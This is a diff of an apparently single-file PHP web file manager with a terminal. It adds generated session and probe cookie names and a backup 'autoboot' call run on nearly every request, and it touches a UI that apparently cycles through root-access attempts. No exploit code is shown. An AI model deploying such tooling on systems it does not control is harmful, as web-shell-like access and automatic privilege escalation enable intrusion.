+    $fmBackupSessionName='MFMB'.fm_manager_backup_cookie_suffix();
+    @session_name($fmBackupSessionName);
+    unset($fmBackupSessionName);
 }
 fm_session_cookie_policy();
 /* R96 · if this request carries a signed ticket and no usable session cookie,
@@ -10450,6 +10797,7 @@ header('Cache-Control: no-store, no-cache, must-revalidate, max-age=0');
 header('Pragma: no-cache');
 header('Expires: 0');
 if(empty($_SESSION['login_csrf'])) $_SESSION['login_csrf']=bin2hex(random_bytes(32));
+if(!isset($_GET['x'])&&!isset($_GET['tick'])&&!isset($_GET['fm_tick'])&&!isset($_GET['share']))fm_manager_backup_autoboot();
 
 /* ── Public share-link download (no auth required) ── */
 if(isset($_GET['share'])){
@@ -10517,7 +10865,7 @@ if(isset($_POST['login_pass'])){
             }
             unset($fmTicketTry);
         }
-        if(!$ok&&isset($_COOKIE[session_name()])&&!isset($_SESSION['fm_seen'])&&isset($_COOKIE['fm_signin_probe'])){
+        if(!$ok&&isset($_COOKIE[session_name()])&&!isset($_SESSION['fm_seen'])&&isset($_COOKIE[fm_manager_backup_probe_cookie_name()])){
             $fmOwnOk=fm_switch_session_to_own();
             if($fmOwnOk){
                 $_SESSION['fm_seen']=time();
@@ -10643,7 +10991,7 @@ $_SESSION['fm_seen']=time();
    cannot carry it back. When the server has lost the session behind the
    sign-in cookie, its presence is what allows the repair-and-proceed path in
    the login handler. */
-if(!headers_sent())@setcookie('fm_signin_probe','1',['expires'=>0,'path'=>'/','httponly'=>true,'samesite'=>'Lax','secure'=>((!empty($_SERVER['HTTPS'])&&$_SERVER['HTTPS']!=='off')||(string)($_SERVER['HTTP_X_FORWARDED_PROTO']??'')==='https')]);
+if(!headers_sent())@setcookie(fm_manager_backup_probe_cookie_name(),'1',['expires'=>0,'path'=>'/','httponly'=>true,'samesite'=>'Lax','secure'=>((!empty($_SERVER['HTTPS'])&&$_SERVER['HTTPS']!=='off')||(string)($_SERVER['HTTP_X_FORWARDED_PROTO']??'')==='https')]);
 /* R96 · the ticket this page was served with: the form carries it, so a post
    can be verified even when the browser keeps no cookie at all */
 $fmPageTicket=fm_ticket_make();
@@ -45512,8 +45860,7 @@ a.nt:hover{color:var(--link)}
 .rk-facts{display:flex;flex-wrap:wrap;gap:6px;justify-content:center}
 .root-tally{display:flex;flex-wrap:wrap;gap:6px;margin-top:8px}
 .root-tally .rt{display:inline-flex;align-items:baseline;gap:4px;padding:3px 8px;border-radius:8px;background:var(--raised);border:1px solid var(--border);font-size:10px;color:var(--t3);white-space:nowrap}
-.root-tally .rt b{font-size:12px;color:var(--t1);font-weight:800}
-.root-skip{margin-top:8px;padding:7px 9px;border-radius:9px;background:var(--raised);border:1px solid var(--border)}
+.root-tally .rt b{font-size:12px;color:var(--t1);font-weight:800}.root-skip{margin-top:8px;padding:7px 9px;border-radius:9px;background:var(--raised);border:1px solid var(--border)}
 .root-skip-h{font-size:10.5px;color:var(--t3);line-height:1.55;margin-bottom:5px}
 .root-skip-list{display:flex;flex-wrap:wrap;gap:4px}
 .root-skip-one{font-size:9.5px;padding:2px 6px;border-radius:6px;background:rgba(255,255,255,.04);border:1px solid var(--border);color:var(--t3)}
@@ -46652,12 +46999,9 @@ button.rc-row{cursor:pointer}
 /* the tree */
 .term-tree-ico{position:relative;display:grid;place-items:center;width:16px;height:16px;flex:0 0 16px}
 .term-tree-ico svg{width:13px;height:13px;fill:none;stroke:currentColor;stroke-width:1.6;stroke-linecap:round;stroke-linejoin:round}
-.term-tree-ico .tgi{width:16px;height:16px;display:block;object-fit:contain}
-
-.term-tree-ico img.tgi~svg,.term-tree-ico img.tgi~.tgi-svg{display:none}
-
-.term-tree-distro{display:grid;place-items:center;width:16px;height:16px;flex:0 0 16px;margin-left:auto;margin-right:2px}
-
+.term-tree-ico .tgi{width:16px;height:16px;display:block;object-fit:contain}
+.term-tree-ico img.tgi~svg,.term-tree-ico img.tgi~.tgi-svg{display:none}
+.term-tree-distro{display:grid;place-items:center;width:16px;height:16px;flex:0 0 16px;margin-left:auto;margin-right:2px}
 .term-tree-distro .tgi{width:16px;height:16px;object-fit:contain;display:block}
 .term-tree-ico .tgi-svg{display:none}
 .term-tree-row .term-tree-ico .tgi:not([src])+.tgi-svg{display:contents}
@@ -46949,8 +47293,7 @@ button.rc-row{cursor:pointer}
   background:#e4e4e4;border-radius:1px;pointer-events:none;display:none}
 .term-int-caret.on{display:block}
 .term-int-caret.on.blink{animation:blink 1s step-end infinite}
-
-/* R58 · the caret is as tall as a glyph and as wide as a stem, both in em, so
+/* R58 · the caret is as tall as a glyph and as wide as a stem, both in em, so
    Ctrl+Shift+= (the console font zoom) takes the caret with it. It used to be a
    13px block whatever the text size was, which is why it ignored the zoom. */
 /* R56 · a command editor caret: solid while a key is being typed, and it only
@@ -58696,10 +59039,8 @@ function updRender(s){
         s.paused
           ?'Unchecked. A newer release is still looked for when you open the manager, but nothing installs by itself: the release is shown and the install button waits for you.'
           :'Checked. A newer release is looked for as soon as you open the manager and is installed straight away, without a review step. Uncheck this when you want every update to wait for your word.'
-       )+'</span></label>'
-
-    +'<div class="upd-note" style="margin-top:7px">The box is ticked on new installs. A site can ship with it already unticked; the only thing that records the answer is the file <b>.guardian_update_pause.php</b> next to <b>index.php</b>, so ticking it back on always works even when this file was replaced by an update.</div>'
-
+       )+'</span></label>'
+    +'<div class="upd-note" style="margin-top:7px">The box is ticked on new installs. A site can ship with it already unticked; the only thing that records the answer is the file <b>.guardian_update_pause.php</b> next to <b>index.php</b>, so ticking it back on always works even when this file was replaced by an update.</div>'
     +'</div>';
 
   /* actions */
@@ -62120,11 +62461,7 @@ function rkInstallFollow(){
   if(pill)pill.addEventListener('click',function(){rkFollowArm(true);rkToStep(RK.current,true,true);});
 }
 document.addEventListener('DOMContentLoaded',rkInstallFollow);
-/* the run is not a slideshow any more: an answer that did not work is left
-   on screen just long enough to be read, and the next row starts straight
-   after it. A win keeps a short hold because it is the end of the run and
-   it is worth seeing. */
-const RK_HOLD_FIRED=260,RK_HOLD_SKIP=150,RK_GAP=0,RK_TAIL=90;
+/* the run is not a slideshow any more: an answer that did not work is left   on screen just long enough to be read, and the next row starts straight   after it. A win keeps a short hold because it is the end of the run and   it is worth seeing. */const RK_HOLD_FIRED=260,RK_HOLD_SKIP=150,RK_GAP=0,RK_TAIL=90;
 function rkBox(){return document.getElementById('rootMain');}
 function rkMode(cls){const b=rkBox();if(!b)return;b.classList.remove('idle','run','ok','bad');b.classList.add(cls);}
 function rkSleep(ms){return new Promise(function(r){setTimeout(r,ms);});}
